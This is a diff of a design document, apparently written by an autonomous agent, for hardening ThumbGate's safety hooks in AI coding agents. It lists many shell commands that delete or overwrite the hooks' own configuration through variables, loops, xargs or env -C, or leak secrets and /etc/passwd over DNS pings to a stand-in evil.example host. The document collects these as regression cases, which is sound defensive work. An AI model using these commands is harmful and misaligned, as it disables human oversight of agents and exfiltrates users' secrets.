@@ -1,90 +1,100 @@
 # Close Kiro Self-Protect & Gateway-Ping Exfiltration Bypasses
 
 *   **Author:** Antigravity (CEO/CTO Autonomous Run, `c8cbfc9b-a510-4e90-9bb1-2924d1c40101`)
-*   **Status:** Proposed
+*   **Status:** In Review
 *   **Date:** 2027-01-01
 
 --------------------------------------------------------------------------------
 
 ## Overview
 
-Post-merge verification on `main` (`cbb6176`) uncovered two security bypass classes introduced by PRs `#7280` (`4b2c6b4`, `AGENT-5333`) and `#7281` (`5c7c2ce`, `AGENT-5330`):
+ThumbGate installs `PreToolUse` safety hooks in AI coding agents including **Kiro** (AWS's agentic IDE). In Kiro, ThumbGate stores its own hook configuration under `.kiro/hooks/` (which agents must never modify or delete), whereas sibling Kiro directories such as `~/.kiro/crew/` hold user/session keys (`token_signing.key`), `.kiro/steering/` holds generated lessons, and `.kiro/specs/` holds plans. Separate from Kiro self-protection, ThumbGate's shared shell baseline (`scripts/security-baseline.js`, rule `tg-sec-dns-exfiltration`) prevents DNS-tunneling data exfiltration where an agent substitutes secret files or environment variables into a hostname queried by `nslookup`/`dig`/`host`/`drill`/`ping` (`ping -c 1 "$SECRET.evil.example"`), while exempting harmless diagnostic `ping "$GW"` calls that read only a local router IP from `route`/`arp`/`ip route`/`netstat`/`networksetup`/`ipconfig`/`scutil`.
 
-1. **`self-protect-kiro-hooks` (`scripts/kiro-hook-gate.js`)**: Narrowing the gate to `.kiro/hooks` checked `cd`/`pushd` and per-word `.kiro/...` segments, leaving escapes open when a shell command accesses `.kiro/hooks` or parent `.kiro` indirectly via variable assignment plus `..` (`K=.kiro/crew; rm -rf "$K/../hooks"`, `"$K/.."`), parameter stripping (`${K%/*}`), `dirname`/`realpath`/`readlink`, `env -C` / `env --chdir`, `for`/`select`/`while read` loops, `find -exec`, or `xargs` placeholders (`-I{}`, `-I%`).
-2. **`tg-sec-dns-exfiltration` (`scripts/security-baseline.js`)**: Allowing local gateway `ping` commands inspected only top-level `parseShell` pipelines for `v=` and `c.words[0] === 'read'`, missing variable mutations via `+=`, `printf -v`, `for`/`select`, `while read`/`IFS=... read`, `mapfile`/`readarray`, `eval`/`source`/namerefs, and filter bypasses inside command substitutions using `grep`/`sed`/`gawk` `-e` flags to mask trailing file operands, `sed` `e`/`r`/`w` commands, and `awk` `getline`/`ENVIRON`/`system` calls.
+Post-merge verification on `main` (`cbb6176`) found two bypass sets introduced by merged PRs `#7280` (`4b2c6b4`, Linear `AGENT-5333`) and `#7281` (`5c7c2ce`, Linear `AGENT-5330` / prior gateway fix `AGENT-5267`):
+
+1. **`self-protect-kiro-hooks` (`scripts/kiro-hook-gate.js`)**: `shellNamesKiroHooks(cmd)` checked raw literal tokens for `cd`/`pushd` and per-word `.kiro/...` segments before dequoting, while `SHELL_MUTATION_RE` only matched direct `.kiro` redirections. This missed quote/backslash splitting (`K=.ki""ro/crew`, `K=.ki\ro/crew`), variable assignment + traversal (`K=.kiro/crew; rm -rf "$K/../hooks"` or `"$K/$D$D/h*ks"`), shell redirections to indirect variables (`K=.kiro/hooks/tg.json; echo '{}' > "$K"`), `env -C` / `--chdir`, `for`/`select`/`while :; do read` loops, `find -exec`, `sh <<< '...'`, `xargs` placeholders (`-I{}`, `-I%`), and parameter stripping (`${K%/*}`, `dirname`/`realpath`/`readlink`).
+2. **`tg-sec-dns-exfiltration` (`scripts/security-baseline.js`)**: In `evaluateSecurityBaseline` -> `checkNetwork`, `gwVarOk(v)` inspected only top-level `parseShell(rawCommand)` pipelines (`pipelines` vs nested subshells in `nested`) for simple `v=` and leading `read` commands, missing `GW+=...`, `GW[0]=...`, `printf -v GW`, attached `printf -v"$X"`, arithmetic/parameter assignments (`(( GW = ... ))`, `unset GW; : "${GW:=...}"`), `for`/`select`, `while read`/`IFS=... read`, `mapfile`/`readarray`, and `eval`/`source`/namerefs. Inside command substitutions (`safeGwSub`), `parseShell` filter inspection missed trailing file operands hidden after `-e`/`--expression`/`--regexp`/`--source` (since `route` pipes via stdin, any file operand lets `grep`/`sed`/`gawk`/`cut`/`head` read arbitrary files), `ip -batch`/`-bhosts` and `arp -fethers`, `sed` execution/file commands (`1s/.*/id/e`, `/x/e id`, `r/etc/passwd`, `{w /tmp/out}`), and `awk` `getline`/`ENVIRON`/`system` or pipe/file redirection (`print "id" | c`).
 
 --------------------------------------------------------------------------------
 
 ## The Problem
 
-1. **Kiro hook deletion via indirect shell references**: An attacker or errant agent can keep `.kiro/crew` clean inside the literal `.kiro` path token and move `..` or `hooks` into a shell variable, `env -C` working-directory switch, `for` iteration variable, or `xargs -I` placeholder, bypassing `shellNamesKiroHooks(cmd)` while mutating `.kiro/hooks`.
-2. **Data exfiltration via `ping "$GW"`**: A command beginning with a benign `GW=$(route -n get default | awk ...)` satisfies `gwVarOk(v)` and can subsequently append secrets with `GW+=...` or `printf -v GW`, overwrite `GW` in a `for`/`while read`/subshell block, or extract arbitrary local files/environment variables inside the substitution using `awk 'BEGIN{print ENVIRON[...]}'`, `awk '{getline ...}'`, `sed 's/.../e'`, or `grep -eroot '/etc/passwd'`.
+1. **Indirect tampering with `.kiro/hooks`**: Keeping `.kiro/crew` clean in the literal `.kiro` token while moving `..`, `hooks`, quotes/backslashes, or the target filename into variables, redirections (`> "$K"`), `env -C`, loops, or `xargs` lets a Kiro `shell` call bypass `selfProtectReason('shell', { command })` (`null` / exit `0`) and overwrite or delete ThumbGate hooks.
+2. **Data exfiltration disguised as gateway `ping "$GW"`**: Passing `GW=$(route -n get default | ...)` anywhere in `ctx.rawCommand` allowed subsequent mutation (`+=`, `[0]=`, `printf -v`, `for`/`while read`, arithmetic) or unsafe filter invocations (`awk` `ENVIRON`/`getline`/pipes, `sed` `e`/`r`/`w`, `grep -e`/`gawk -e` file operands) to bypass `tg-sec-dns-exfiltration` and leak secrets over DNS queries.
 
 --------------------------------------------------------------------------------
 
 ## Goals
 
-*   Block all four indirect Kiro self-protect bypass vectors (`variable + ..`, `env -C`/`--chdir`, `for`/`while read`, `xargs` placeholders) plus `dirname`/parameter-stripping and `find -exec`, without adding false positives on direct `~/.kiro/crew` maintenance.
-*   Block all indirect gateway variable reassignments (`+=`, `printf -v`, `for`/`select`, `read`/`while read`/`mapfile`/`readarray`, nested subshells, `eval`/`source`/namerefs) and unsafe filter constructs (`grep`/`sed`/`awk`/`gawk`/`cut`/`head`/`tail` file operands, `sed` `e`/`r`/`w`, `awk` `getline`/`ENVIRON`/`system`).
-*   Maintain linear-time parsing/scanning (zero ReDoS patterns per `scripts/codeql-preflight.js`) and preserve existing benign `AGENT-5267` gateway-ping and `.kiro/crew` test cases.
+*   Close all indirect Kiro self-protect bypasses: quote/backslash token splitting (`.ki""ro`, `.ki\ro`), variable assignment holding `.kiro` paths + `$`/redirection (`> "$K"`, `$K/../hooks`, `$K/$D$D`), parameter stripping (`${...}`), `dirname`/`realpath`/`readlink`, `env -C`/`--chdir` scoped to `.kiro` pipeline segments, `for`/`select`/`while ... read`, `find -exec`/`-execdir`, `sh -c`/`sh <<<`, and `xargs` placeholders, without false-positive blocks on unrelated `env -C` commands or direct `~/.kiro/crew` cleanup.
+*   Fail closed in `gwVarOk(v)` (`scripts/security-baseline.js`) by collecting commands across both top-level `pipelines` and `nested` subshells (`collectAllCmds` returns `null` beyond 80 commands / 40 nested scripts, causing `gwVarOk` -> `false` -> `evaluateSecurityBaseline` returns `'deny'`) and rejecting all indirect variable writes (`+=`, array `[idx]=`, `printf -v`, `for`/`select`, `read`/`while read`/`mapfile`/`readarray`, `unset`, `let`, arithmetic `(( ... = ))`, `${v:=...}`, `eval`/`source`/namerefs).
+*   Replace permissive filter checks in `safeGwSub` with an option-state parser (`parseFilterArgs`), a positive allowlist parser for `sed` clauses (`isSafeSedScript`: addresses + only `p`/`n`/`d`/`q`/`=` or `s` with `[gp0-9]*` flags), strict `awk` checking (`isSafeAwkProg`: blocking `getline`, `ENVIRON`, `system`, `SYMTAB`, `PROCINFO`, `ARGV`, `ARGC`, `FILENAME`, `close`, non-`||` pipes, and `>`/`>>` redirects while allowing regex escapes like `default\.gw`), and explicit `-b`/`-f`/`-batch`/`-file` rejection on gateway subcommands.
+*   Preserve existing benign `AGENT-5267` gateway-ping and `.kiro/crew` workflows and pass all unit, CodeQL static analysis, changeset, package-budget, and PR-size gates.
 
 ## Non-Goals
 
-*   Sandboxing arbitrary dynamic subshells or `eval` inside gateway-ping commands (fail closed instead).
-*   Changing `self-protect-kiro-hooks` behavior for non-shell `Write`/`Edit` file tool paths (already normalized with `path.posix.normalize`).
+*   Executing or symbolically evaluating `eval`, `source`, or dynamic arithmetic/namerefs inside gateway `ping` commands (all such calls fail closed with `'deny'`).
+*   Changing `self-protect-kiro-hooks` behavior for Kiro `Write`/`Edit` file tool paths (already canonicalized via `path.posix.normalize`).
 
 --------------------------------------------------------------------------------
 
 ## Critical User Journeys (CUJs)
 
 ### CUJ 1: Legitimate `~/.kiro/crew` maintenance
-*   **Given**: A Kiro `shell` tool call directly deletes or edits a file under `~/.kiro/crew` (e.g. `rm ~/.kiro/crew/token_signing.key`, `env -C ~/.kiro/crew rm token_signing.key`, `for f in ~/.kiro/crew/*.key; do rm "$f"; done`) without traversal (`..`), `hooks`, path-stripping parameter expansion, or `xargs` replacement placeholders.
+*   **Given**: A Kiro `shell` tool call mutates files under `~/.kiro/crew` or unrelated directories (e.g., `rm ~/.kiro/crew/token_signing.key`, `env -C ~/.kiro/crew rm token_signing.key`, `env -C /tmp rm foo && touch ~/.kiro/crew/bar`, `for f in ~/.kiro/crew/*.key; do rm "$f"; done`) without variable-held `.kiro` paths, `..`, `hooks`, path-stripping parameter expansion, or `xargs` replacement placeholders.
 *   **When**: `selfProtectReason('shell', { command })` executes.
-*   **Then**: Returns `null` (exit `0` allowed).
+*   **Then**: Returns `null` (allowed, exit `0`). (Note: `env -C "$HOME/.kiro/crew" rm token_signing.key` intentionally errs fail-closed if `$` appears in the same `env -C` segment.)
 
 ### CUJ 2: Indirect `.kiro/hooks` tampering attempt
-*   **Given**: A Kiro `shell` command uses variable traversal (`K=.kiro/crew; rm -rf "$K/../hooks"`), `env -C ~/.kiro/crew rm -rf ../hooks`, `for p in .kiro/crew; do rm -rf "$p/../hooks"; done`, or `echo ~/.kiro/crew | xargs -I{} rm -rf {}/../hooks`.
+*   **Given**: A Kiro `shell` command uses indirect `.kiro` mutations (`K=.ki""ro/crew; rm -rf "$K/../hooks"`, `K=.ki\ro/crew; rm -rf "$K/../hooks"`, `K=.kiro/hooks/tg.json; echo "{}" > "$K"`, `K=~/.kiro/crew; D=.; rm -rf "$K/$D$D/h*ks"`, `env -C ~/.kiro/crew rm -rf ../hooks`, `for p in .kiro/crew; do rm -rf "$p/../hooks"; done`, `while :; do read -r p; rm -rf "$p/../hooks"; done <<< .kiro/crew`, `echo ~/.kiro/crew | xargs -I{} rm -rf {}/../hooks`, `sh <<< "rm -rf ~/.kiro/hooks"`).
 *   **When**: `selfProtectReason('shell', { command })` executes.
-*   **Then**: Returns `SELF_PROTECT_REASON` (`self-protect-kiro-hooks`, exit `2` blocked).
+*   **Then**: Returns `SELF_PROTECT_REASON` (`self-protect-kiro-hooks`, blocked exit `2`).
 
-### CUJ 3: Safe local gateway ping diagnostic vs DNS exfiltration
-*   **Given**: `GW=$(route -n get default | awk '/gateway:/{print $2}') && ping -c 2 "$GW"` vs exfiltration variants using `GW+=...`, `printf -v GW`, `for`/`while read`, `awk 'BEGIN{print ENVIRON[...]}'`, or `grep -eroot '/etc/passwd'`.
+### CUJ 3: Safe local gateway ping vs DNS exfiltration
+*   **Given**: Valid gateway diagnostics (`GW=$(route -n get default | awk '/gateway:/{print $2}') && ping -c 2 "$GW"`, `awk '/default\.gw/{print $2}'`) vs exfiltration variants (`GW+=...`, `GW[0]=...`, `printf -v GW`, `printf -v"$X"`, `(( GW = 1 ))`, `unset GW; : "${GW:=...}"`, `for`/`while read`, `sed '1s/.*/id/e'`, `sed '/gateway/e id'`, `sed 'r/etc/passwd'`, `awk 'BEGIN{print ENVIRON[...]}'`, `awk 'BEGIN{c="sh"; print "id" | c}'`, `grep -eroot '/etc/passwd'`, `ip -batch hosts route`, `arp -fethers`).
 *   **When**: `evaluateSecurityBaseline` runs `checkNetwork`.
-*   **Then**: Benign gateway ping returns `'allow'`; all exfiltration variants return `'deny'` with gate `'tg-sec-dns-exfiltration'`.
+*   **Then**: Benign gateway ping returns `'allow'`; all exfiltration variants return `'deny'` (`tg-sec-dns-exfiltration`).
 
 --------------------------------------------------------------------------------
 
 ## Technical Plan (Architecture)
 
 1. **`scripts/kiro-hook-gate.js`**:
-   *   Extract `hasUnescapedKiroTargetIndirection(cmd)` called at the top of `shellNamesKiroHooks(cmd)`.
-   *   When `.kiro` appears at a word/path boundary, return `true` if the command mixes `.kiro` with shell/interpreter/`eval` pipes, path manipulation (`${...#/%/:}`, `dirname`, `realpath`, `readlink`), `..` paired with `$`/`\``, `cd`/`pushd`/`env -C`/`env --chdir`/`find -exec(dir)` paired with traversal/variables/`hooks`/bare `.kiro`/`{}`/chained cwd shifts, or `xargs`/`for`/`select`/`while read` paired with traversal/placeholders/`hooks`.
-   *   Retain the existing single-pass quote-aware word tokenizer to catch direct `.kiro`, `.kiro/hooks`, globs, and backslash/dot-dot segments.
+   *   `tokenizeShellWords(cmd)` performs single-pass quote/escape tokenization and sets `unclosed = true` on unterminated quotes (failing closed when `.kiro` appears).
+   *   Compute `dequoted = words.join(' ').replace(/\\([A-Za-z0-9._/-])/g, '$1')` so quote-splitting (`.ki""ro`) and backslash obfuscation (`.ki\ro`) normalize to `.kiro` while preserving raw `cmd` for `$`/`` ` `` checks.
+   *   `hasUnescapedKiroTargetIndirection(cmd, dequoted)` checks both raw `cmd` and `dequoted` whenever `.kiro` matches a word boundary (`kiroAtBoundary`):
+       *   Inline script/heredoc/eval runners (`| sh`, `sh -c`, `sh <<<`, `python -c`, `node -e`, `ruby -e`, `perl -e`, `eval`, `source`).
+       *   Path manipulation (`${...#/%/:}`, `dirname`, `realpath`, `readlink`), `..` alongside `$`/`` ` `` (`hasDotDot && hasVarOrSub`), OR any variable assignment holding a `.kiro` path paired with `$`/`` ` `` (`assignsKiroVar && hasVarOrSub`, e.g. `K=.kiro/crew; rm -rf "$K/$D$D"` or `K=.kiro/hooks/x; echo '{}' > "$K"`).
+       *   Per-segment `cd`/`pushd`/`env -C`/`--chdir`/`find -exec(dir)` check (scoped to segments containing `.kiro` so an unrelated `env -C /tmp rm foo && touch ~/.kiro/crew/bar` stays allowed) + chained multi-`cd`/`env -C` across segments.
+       *   `xargs` paired with `..`/placeholders/`hooks`/`$`/`-I`/`--replace`, and `for`/`select`/`while ... read` (spanning newlines/semicolons via `[\s\S]*?`) paired with `..` or `hooks`/bare `.kiro` (so benign `for f in ~/.kiro/crew/*.key; do rm "$f"; done` remains allowed).
+   *   In `selfProtectReason`, match either `SHELL_MUTATION_RE` OR `SHELL_REDIRECT_MUTATION_RE` (`\d*>>?|<>` targeting non-`/dev/null`, non-fd endpoints) after strips of `/dev/null` redirections whenever `shellNamesKiroHooks(c)` is true.
 
 2. **`scripts/security-baseline.js` (`checkNetwork`, `tg-sec-dns-exfiltration`)**:
-   *   `collectAllCmds(src)`: bounded BFS over `parseShell` `pipelines` and `nested` sub-scripts (failing closed above 80 commands / 40 nested scripts) so subshells and nested blocks cannot hide variable reassignments.
-   *   `writesTargetVar(c, v)`: strips leading env assignments and shell prefixes (`while`, `until`, `if`, `command`, `builtin`, `time`, `exec`) via `commandHeadAfterPrefixes`, catching `${v}=`, `${v}+=`, `read`/`mapfile`/`readarray`, `printf -v`, and `for`/`select` loop variables; `gwVarOk(v)` additionally fails closed on `eval`, `source`, `.`, or `declare`/`typeset`/`local` `-n` namerefs anywhere in `rawCommand`.
-   *   `parseFilterArgs(c)` and linear `sedScriptUnsafe(script)`: validate allowed pipeline filters (`awk`/`gawk`/`mawk`, `grep`/`egrep`, `sed`, `cut`, `tr`, `head`, `tail`) using explicit option state machines so `-e`/`--expression`/`--regexp`/`--source`/`-F`/`-d`/`-f`/`-n` cannot leave trailing file operands uninspected, and reject `sed` `e`/`r`/`w` execution/file commands and `awk` `getline`/`ENVIRON`/`system`/`SYMTAB`/`PROCINFO`/`ARGV`/`ARGC`/`FILENAME`/`@load`/`@include`/`/dev/`.
+   *   `collectAllCmds(src)`: BFS queue across `parseShell` `pipelines` and `nested` sub-scripts up to 80 commands / 40 nested items (`null` fail-closed on overflow).
+   *   `gwVarOk(v)` / `writesTargetVar(c, v)`: rejects `unset`, `let`, arithmetic `(( ... = ... ))`, `${v:=...}` / `${v=...}`, `eval`/`source`/`.`/`declare -n`/`local -n`/`typeset -n`; flags every write to `v` via scalar/array assignment (`v=`, `v+=`, `v[...]=`, `v[...]+=`), prefix-stripped `read`/`mapfile`/`readarray`, `printf -v` (including separate/attached dynamic targets `c.dyn`), and `for`/`select`; requires every hit to equal single-word `${v}=${DYN}` backed by `safeGwSub(c.subs[0])`.
+   *   `safeGwSub(s)`: rejects single- or double-dash `-b`/`-f`/`-batch`/`-file` flags on `hw`, validates filter commands via `parseFilterArgs(c)` (forbidding file operands after `-e`/`--expression`/`--regexp`/`--source` and forbidding unescaped `\.[a-z]{2,}\b` while allowing `default\.gw`), `isSafeSedScript(script)` (positive clause allowlist), and `isSafeAwkProg(prog)` (blocking `getline`, `ENVIRON`, `system`, `SYMTAB`, `PROCINFO`, `ARGV`, `ARGC`, `FILENAME`, `close`, single `|` outside regex/`||`, and `>`/`>>` redirects).
 
 --------------------------------------------------------------------------------
 
 ## Alternatives Considered
 
-### Alternative A: Revert `#7280` and `#7281` completely
-*   **Pros**: Minimal code surface; immediately eliminates new bypasses.
-*   **Cons**: Re-introduces the original `AGENT-5333` (`~/.kiro/crew` blocks) and `AGENT-5330` (safe gateway `ping` blocks) false positives that broke legitimate user workflows.
-*   **Reason for Rejection**: Rejected by author: fixing the bypass vectors while preserving the verified benign workflows solves both security and usability without regression.
+### Alternative A: Revert `#7280` and `#7281`
+*   **Pros**: Minimal code delta.
+*   **Cons**: Restores false-positive blocks against `~/.kiro/crew` (`AGENT-5333`) and safe local gateway `ping` (`AGENT-5330` / `AGENT-5267`).
+*   **Reason for Rejection**: Rejected by author: targeted hardening eliminates bypasses while preserving user workflows.
 
-### Alternative B: Regex-only hardening inside `safeGwSub` and `gwVarOk`
-*   **Pros**: Fewer lines than structured token walkers.
-*   **Cons**: Complex lookaround/quantifier regexes risk CodeQL `js/polynomial-redos` alerts and remain brittle against prefix commands (`while`, `IFS=:`, attached `-e` flags).
-*   **Reason for Rejection**: Rejected by author: explicit token/option state machines are clearer, linear-time, and pass CodeQL preflight cleanly.
+### Alternative B: Regex-only patching without structural tokenization or positive allowlists
+*   **Pros**: Fewer helper functions.
+*   **Cons**: Multi-delimiter `sed` clauses, nested `awk` string/regex contexts, and nested bash quote/escape unescaping cannot be verified safely with regexes alone and risk CodeQL `js/polynomial-redos`.
+*   **Reason for Rejection**: Rejected by author: linear scanners and option state machines provide predictable complexity and complete coverage.
 
 --------------------------------------------------------------------------------
 
-## Non-Functional Requirements
+## Risks & Mitigations
 
-*   **Security & Performance**: Bounded command collection (`80` commands / `40` nested scripts max) and linear delimiter scanning in `sedScriptUnsafe` guarantee bounded runtime without ReDoS risk.
+*   **Shell parser divergence (`zsh`/`bash` vs `parseShell` / `tokenizeShellWords`)**: Unusual parameter-expansion or indirect-expansion (`eval`/`${!ref}`) forms cannot be resolved statically without executing shell code. Mitigation: `gwVarOk` fails closed (`false` -> `'deny'`) on `eval`, `source`, `.`, namerefs, arithmetic `(( ... = ))`, dynamic `printf -v`, `unset`, and overflow above 80 commands / 40 nested scripts; `shellNamesKiroHooks` fails closed on unclosed quotes, parameter stripping, and variable-held `.kiro` paths.
+*   **Fail-closed false positives**: Legitimate scripts that pair `env -C` with `$HOME` inside the exact `.kiro` segment (`env -C "$HOME/.kiro/crew" rm x`) or write complex multi-branch `awk`/`sed` gateway extractors are conservatively blocked/denied. Mitigation: direct paths (`rm ~/.kiro/crew/...`) and standard `route`/`ip`/`netstat`/`ipconfig` + simple `awk`/`sed`/`grep`/`cut`/`head` pipelines remain allowed and covered by positive regression tests.
+*   **Regex backtracking (`ReDoS`)**: Static checks can hit polynomial runtime on crafted strings. Mitigation: `isSafeSedScript` and `isSafeAwkProg` use linear single-pass character scanners checked by `scripts/codeql-preflight.js`.
 
 --------------------------------------------------------------------------------
 
@@ -93,22 +103,24 @@ Post-merge verification on `main` (`cbb6176`) uncovered two security bypass clas
 ### Target Files to Create/Modify
 
 #### 1. `scripts/kiro-hook-gate.js` (Modify)
-*   **Type / Scope**: Kiro PreToolUse security gate.
-*   **Proposed Changes**: Add `hasUnescapedKiroTargetIndirection(cmd)` and call it at entry to `shellNamesKiroHooks(cmd)` to close `variable + ..`, `env -C`/`--chdir`, `for`/`select`/`while read`, `find -exec`, `xargs`, and parameter-stripping bypasses while preserving non-hook `.kiro/crew` commands.
+*   **Type / Scope**: Kiro PreToolUse security gate (`self-protect-kiro-hooks`).
+*   **Proposed Changes**: Add `tokenizeShellWords`, `hasUnescapedKiroTargetIndirection`, dequoted `.kiro` detection, and `SHELL_REDIRECT_MUTATION_RE` handling in `shellNamesKiroHooks` and `selfProtectReason`.
 
 #### 2. `scripts/security-baseline.js` (Modify)
-*   **Type / Scope**: Shared baseline security rules (`checkNetwork`, `tg-sec-dns-exfiltration`).
-*   **Proposed Changes**: Add `collectAllCmds`, `sedScriptUnsafe`, `parseFilterArgs`, `commandHeadAfterPrefixes`, and `writesTargetVar` inside the `tg-sec-dns-exfiltration` block to enforce strict variable-assignment provenance across nested blocks and option-aware filter argument/script checks.
+*   **Type / Scope**: Baseline security engine (`checkNetwork`, `tg-sec-dns-exfiltration`).
+*   **Proposed Changes**: Add `collectAllCmds`, `isSafeSedScript`, `isSafeAwkProg`, `parseFilterArgs`, `commandHeadAfterPrefixes`, `writesTargetVar`, and hardened `safeGwSub`/`gwVarOk`.
 
 #### 3. `tests/kiro-hooks.test.js` & `tests/security-baseline.test.js` (Modify)
-*   **Type / Scope**: Regression test suites.
-*   **Proposed Changes**: Add 12 indirect Kiro bypass block assertions in `tests/kiro-hooks.test.js` and 17 DNS/ping exfiltration deny assertions plus 2 benign gateway-ping controls in `tests/security-baseline.test.js`.
+*   **Type / Scope**: Unit/regression tests.
+*   **Proposed Changes**: Add regression suites covering all Kiro indirect bypasses, `env -C`/loop benign controls, ping variable/array/printf/arithmetic/filter bypasses, `sed`/`awk`/`ip`/`arp` edge cases, and escaped regex controls (`default\.gw`).
 
-### Verification Plan
+### Verification Plan (Acceptance Criteria)
 
-*   **Unit Tests**: `node --test tests/kiro-hooks.test.js` (29/29 pass), `npm run test:security-baseline` (260/260 pass), `node --test tests/package-budget.test.js tests/package-boundary.test.js tests/public-bundle-ratchet.test.js` (18/18 pass).
-*   **Static Analysis & CI Gates**: `node scripts/codeql-preflight.js --base origin/main --head HEAD` (0 errors/warnings), `GITHUB_BASE_REF=main npm run changeset:check`, `node scripts/pr-size-check.js --base origin/main --head HEAD`, `node scripts/design-review-gate.js check --base origin/main --head HEAD`.
+*   **Regression Tests**: `node --test tests/kiro-hooks.test.js` (all pass, 0 fail), `npm run test:security-baseline` (all pass, 0 fail).
+*   **Static Analysis (CodeQL local preflight)**: `node scripts/codeql-preflight.js --base origin/main --head HEAD` passes with 0 errors and 0 warnings (ensuring no ReDoS or injection patterns).
+*   **Release / Bundle Integrity**: `GITHUB_BASE_REF=main npm run changeset:check`, `node scripts/pr-size-check.js --base origin/main --head HEAD`, and `node --test tests/package-budget.test.js tests/package-boundary.test.js tests/public-bundle-ratchet.test.js` (ensuring tarball size/file count remain within PR budget receipts) all exit 0.
+*   **Design Gate**: `node scripts/design-review-gate.js verify docs/designs/2027-01-01-kiro-and-ping-bypass-fixes.md` and `PR_BODY="Design-Doc: docs/designs/2027-01-01-kiro-and-ping-bypass-fixes.md" node scripts/design-review-gate.js check --base origin/main --head HEAD` exit 0.
 
 --------------------------------------------------------------------------------
 
-*Drafted with EGM*
+*Drafted with Elephant-Goldfish Model (EGM)*
